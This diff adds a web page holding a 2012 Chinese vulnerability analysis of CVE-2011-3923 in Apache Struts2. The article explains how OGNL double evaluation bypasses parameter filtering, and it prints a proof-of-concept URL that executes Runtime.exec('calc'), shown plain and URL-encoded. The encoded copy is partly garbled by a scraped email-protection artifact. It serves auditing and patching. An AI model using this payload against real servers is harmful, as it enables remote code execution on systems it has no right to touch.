@@ -1,0 +1,184 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Struts2漏洞分析之Ognl表达式特性引发的新思路</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Struts2漏洞分析之Ognl表达式特性引发的新思路</h1>
+
+<div class="meta">
+
+作者：唐门三少
+
+<br>
+
+发布时间：2012-12-14 14:23:18
+
+<br>
+
+浏览：4472
+
+&nbsp;&nbsp;
+
+评论：16
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Struts2漏洞分析之Ognl表达式特性引发的新思路</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-12-14 14:23:18</span>
+<span class="meta_comments"><a href="articles-21197.html#comments">16</a></span>
+                        <span class="meta_author"><a href="members-profile-5945.html" title="唐门三少" rel="author" class="article-meta-data"><i class="fa fa-user"></i>唐门三少</a></span>
+                        <span class="meta_eyes">4472</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+<strong><font size="4">0x01 摘要</font></strong><br>
+&nbsp; &nbsp;&nbsp; &nbsp;在Ognl表达式中，会将被括号“()”包含的变量内容当做Ognl表达式执行。Ognl表达式的这一特性，引发出一种新的攻击思路。通过将恶意代码存储到变量中，然后在调用Ognl表达式的函数中使用这个变量来执行恶意的代码，从而实现攻击。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;本文将会以CVE-2011-3923漏洞作为示例，描述这种利用思路的具体过程。但是，本文的内容绝不仅仅局限于这个漏洞，在实际的审计过程中，这种思路可以用来发现很多类似的漏洞。<br>
+<strong><font size="4">0x02 背景介绍与原理分析</font></strong><br>
+&nbsp; &nbsp;&nbsp; &nbsp;这个漏洞和CVE-2010-1870很相似，都是是通过Ognl表达式执行java，来达到远程代码执行的效果。我们先来回顾下CVE-2010-1870漏洞，它是攻击者通过get方法提交Ognl表达式，直接来调用java的静态方法来实现代码执行。这个问题爆出来后，struts官方加强了对于用户提交内容的审核，禁止使用“#”、“\”等特殊字符作为参数提交。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;那么这样我们就没有办法远程执行Ognl表达式了吗？当然不，Ognl给我们提供了另一种执行它的方法，我们来看下官方文档中一部分的内容：<br>
+<div class="quote"><blockquote>For example, this expression<br>
+#fact(30H)<br>
+looks up the fact variable, and interprets the value of that variable as an OGNL expression using the BigInteger representation of 30 as the rootobject. See below for an example of setting the fact variable with an expression that returns the factorial of its argument. Note that there is an ambiguity in OGNL's syntax between this double evaluation operator and a method call. OGNL resolves this ambiguity by calling anything that looks like a method call, a method call. For example, if the current object had a fact property that held an OGNL factorial expression, you could not use this approach to call it<br>
+fact(30H)<br>
+<font color="Red">because OGNL would interpret this as a call to the fact method. You could force the interpretation you want by surrounding the property reference by parentheses:<br>
+(fact)(30H)</font></blockquote></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp;Ognl表达式给我们提供了“#fack()”这样调用上下文对象方法的功能，我们需要留意的是红色文字，大概的意思如下：如果你想要调用上下文环境中对象的方法，可以使用“(fact)()”这种格式来书写。<br>
+而在测试过程中发现，(one)(two)这种形式的Ognl表达式，会先将one当做另一个Ognl表达式先执行一遍，然后再继续他后面的工作。这样的话，如果程序在调用某一可以执行Ognl表达式的函数时，我们通过变量将恶意的表达式传入，那么，struts所做的那些过滤便成为了一扇“透明的门”。<br>
+0x03 实例模拟与跟踪<br>
+&nbsp; &nbsp;&nbsp; &nbsp;在正常的调用中，我们找到了setValue这个函数，它的作用是根据Ognl表达式对目标进行赋值，在这个过程中Ognl表达式会执行。而struts2中通过在继承ActionSupport的类中，设置setter和getter方法，可以实现用户通过get和post方法直接为私有成员变量赋值。这种方法便会用到setValue这个函数。下面我们来搭建一个这样的类：<div id="code0"><pre><code class="java">package action;<br>
+import ognl.Ognl;<br>
+import com.opensymphony.xwork2.ActionSupport;<br>
+<br>
+public class HelloWorld extends ActionSupport{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; private String tang3;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; public void settang3(String tang3) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;this.tang3 = tang3;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp;&nbsp;public String gettang3() {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return tang3;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp;&nbsp;public String execute() throws Exception {&nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;System.out.println(tang3);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return SUCCESS;<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;}<br>
+}</code></pre></div>上面的这段代码只是简单的实现了接受参数“tang3”，并将它的内容打印到控制台中的功能。在跟踪它的过程中发现，用户提交的参数时，会通过调用com.opensymphony.xwork2.interceptor.ParametersInterceptor这个类中的set Parameters方法来获取参数，而这个方法会调用setValue函数，代码如下：<div id="code1"><pre><code class="java">if (acceptableName) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; Object value = entry.getValue();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; try {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; [color=Red] stack.setValue(name, value);[/color]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; } catch (RuntimeException e) {</code></pre></div>注意红色字体部分，name参数是Ognl表达式部分，value是被赋值的对象，而之前的CVE-2010-1870漏洞，也是通过这个函数执行的Ognl表达式。下面我们来看下如何结合前面讲到的内容来让这个函数执行我们需要的Java代码。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;按照之前我们所说的Ognl表达式特性，我们应该构造这样的url：<div id="code2"><pre><code class="php">/helloword.acton?tang3=&lt;OGNL statement&gt;&amp;(tang3)('meh')=1</code></pre></div>提交这样的url后，web server将会做两件事，第一，将Ognl表达式内容存进了tang3变量中；第二，名为(tang3)('meh')的http参数将会被当做另一个Ognl表达式执行，并且action属性tang3将会从action中恢复内容，即变成了(&lt;OGNL statement&gt;)(‘meh’)。<br>
+&nbsp; &nbsp;&nbsp; &nbsp; 因为http参数传入到变量中会自动进行url解码，那么我们便可以使用url编码“#”这样的特定字符，来绕过正则表达式的过滤。<br>
+在构造语句中还需要注意的一点就是，我们要确保tang3属性中的内容先被执行。所以这里需要一个小技巧，在提交参数时，使用z[(tang3)(‘meh’)]=1这种形式的参数，可以确保tang3变量被首先执行。下面我们构造一条可以弹出计算器的url：<div id="code3"><pre><code class="java">/helloworld.action?tang3=(#context["xwork.MethodAccessor.denyMethodExecution"]= new java.lang.Boolean(false), #_memberAccess["allowStaticMethodAccess"]=true, @java.lang.Runtime@getRuntime().exec('calc'))(meh)&amp;z[(tang3)('meh')]=1</code></pre></div>url编码后：<div id="code4"><pre><code class="java">/helloworld.action?tang3=%28%23context["xwork.MethodAccessor.denyMethodExecution"]%3D+new+java.lang.Boolean%28false%29,%20%23_memberAccess["allowStaticMethodAccess"]%3dtrue,%[email]<a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="87b5b7c7ede6f1e6a9ebe6e9e0a9d5f2e9f3eeeae2">[email&nbsp;protected]</a>[/email]@getRuntime%28%29.exec%28%27calc%27%29%29%28meh%29&amp;z[%28tang3%29%28%27meh%27%29]=1</code></pre></div>效果如下图：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1212/1212141422d27f27dbc3696442.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1212/1212141422d27f27dbc3696442.png" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp;&nbsp;从最下面的红色框中，我们可以看出，控制台打印出的tang3变量的内容，就是我们刚才输入的代码。<br>
+<strong><font size="4">0x04 总结</font></strong><br>
+&nbsp; &nbsp;&nbsp; &nbsp;1.&nbsp;&nbsp;这个漏洞的利用方法，存在局限性，目标代码需要有一个私有成员变量可以直接通过http参数赋值。同时，攻击者需要知道这个私有成员的名字。不过从代码审计的角度来看，可以很容易发现这种问题。但是，由于大部分使用struts框架搭建的网站都是闭源的，导致很难进行白盒测试。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;2.&nbsp;&nbsp;这个问题在struts2.3.1.2版本之后便已经修复了，官方补丁的修复原文如下：<br>
+The regex pattern inside the ParameterInterceptor was changed to provide a more narrow space of acceptable parameter names. <br>
+Furthermore the new setParameter method provided by the value stack will allow no more eval expression inside the param names.<br>
+修复方法就是，进一步减少ParameterInterceptor中白名单包含的内容，并且禁止参数名执行正则表达式<br>
+&nbsp; &nbsp;&nbsp; &nbsp;3.&nbsp;&nbsp;Ognl表达式的强大，能够明显的从struts所爆出的这些漏洞中看出。只要存在调用Ognl表达式的函数，都有可能出现代码执行问题。我在之前的《Struts2漏洞浅析之Ongl代码执行分析》一文中，称findValue为struts中的eval函数，明显的有些狭隘了。Ognl表达式才称得上是eval函数，在代码的编写的过程中要小心的处理它的表达式。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;4.&nbsp; &nbsp;再次重申在本文开始处所强调的，这篇文章并不仅仅局限于CVE-2011-3923这个漏洞，而且，它已经被修补了。本文的目的是，希望读者能够通过这个漏洞，了解到通过括号包裹变量，执行Ognl表达式这个特性，以此为我们在日后的审计增加一个思路。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/59/45_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5945.html"><span>唐门三少</span></a><span class="posts">17篇文章</span><span class="posts">105篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                        <a href="http://weibo.com/iamtang3" target="_blank"></a><li><a href="http://weibo.com/iamtang3" target="_blank"><img src="/images/share/ico_qqweibo.png" alt="http://weibo.com/iamtang3" style="vertical-align:text-top;"></a></li>        </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
